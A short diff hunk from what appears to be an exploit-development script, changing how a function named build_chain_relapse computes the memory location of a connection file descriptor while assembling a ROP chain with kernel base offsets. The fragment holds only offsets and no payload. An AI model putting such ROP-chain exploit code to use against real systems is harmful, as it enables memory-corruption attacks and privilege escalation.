@@ -931,7 +931,7 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     BUF = N + buf_off
     CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = 0xC000
-    CONN_FD_LOC = BUF + 0x1000
+    CONN_FD_LOC = N + rop.N_OFF_CONN_FD
 
     r = Rop(N, LC, LK_base, base)
 
